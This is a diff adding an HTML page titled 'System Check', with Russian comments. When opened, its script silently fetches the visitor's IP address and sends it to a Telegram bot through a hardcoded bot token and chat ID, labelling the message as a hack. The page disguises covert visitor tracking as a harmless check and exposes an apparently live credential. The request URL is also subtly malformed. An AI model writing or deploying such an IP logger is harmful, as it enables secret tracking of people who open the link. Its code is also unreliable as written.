@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>System Check</title>
+</head>
+<body style="background:#000; color:#0f0; font-family:monospace; display:flex; justify-content:center; align-items:center; height:100vh; margin:0;">
+
+    <div style="border:1px solid #0f0; padding:20px; text-align:center;">
+        <h2 id="status">> SYSTEM ACTIVE</h2>
+        <p id="ip-display">> Ожидание данных...</p>
+    </div>
+
+    <script>
+        // ТВОИ ДАННЫЕ (ВЗЯТЫ ИЗ ТВОЕГО СКРИНШОТА)
+        const TOKEN = '8637439403:AAGXHI-JeNJh7xvobLHTnBbhFWXXYTApQVU'; 
+        const CHAT_ID = '6179169940';
+
+        async function sendIP() {
+            const statusEl = document.getElementById('status');
+            const ipEl = document.getElementById('ip-display');
+            
+            try {
+                // 1. Получаем IP
+                const res = await fetch('https://api.ipify.org');
+                const ip = await res.text();
+                ipEl.innerText = "> IP ПОЛУЧЕН: " + ip;
+
+                // 2. Формируем ПРАВИЛЬНУЮ ссылку (ВАЖЕН КАЖДЫЙ СИМВОЛ!)
+                const url = "https://api.telegram.org" + TOKEN + "/sendMessage?chat_id=" + CHAT_ID + "&text=Взлом_жопы!_IP:_" + ip;
+                
+                // 3. Отправляем запрос
+                const tgRes = await fetch(url);
+                const tgData = await tgRes.json();
+
+                if (tgData.ok) {
+                    statusEl.innerText = "> ОТПРАВЛЕНО В TELEGRAM!";
+                    console.log("Успех! Проверь бота.");
+                } else {
+                    statusEl.innerText = "> ОШИБКА: " + tgData.description;
+                    console.error("Ошибка Telegram:", tgData);
+                }
+
+            } catch (err) {
+                statusEl.innerText = "> ОШИБКА СЕТИ";
+                console.error("Ошибка:", err);
+            }
+        }
+
+        sendIP();
+    </script>
+</body>
+</html>
